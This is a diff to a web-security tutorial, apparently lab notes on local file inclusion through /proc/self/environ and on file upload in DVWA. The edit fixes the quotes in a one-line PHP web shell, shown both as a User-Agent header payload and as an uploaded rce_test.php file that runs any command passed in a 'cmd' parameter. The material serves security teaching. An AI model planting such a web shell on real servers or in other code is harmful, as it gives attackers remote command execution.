@@ -169,7 +169,7 @@ The file located under /proc/self/environ holds many environment variables, such
 
 One example of attack is if we change HTTP_USER_AGENT to  
 
-```<?php system($_GET[‘cmd’]);?>```
+```<?php system($_GET['cmd']);?>```
 
 this line of code tells the website to execute (server side) whatever follows the parameter **cmd**. 
 
@@ -207,7 +207,7 @@ Example:
 Let's create a file called rce_test.php
 
 ```
-<?php system($_GET[‘cmd’]); ?>
+<?php system($_GET['cmd']); ?>
 ````
 
 On DVWA, under the File Upload tab, upload rce_test.php. 
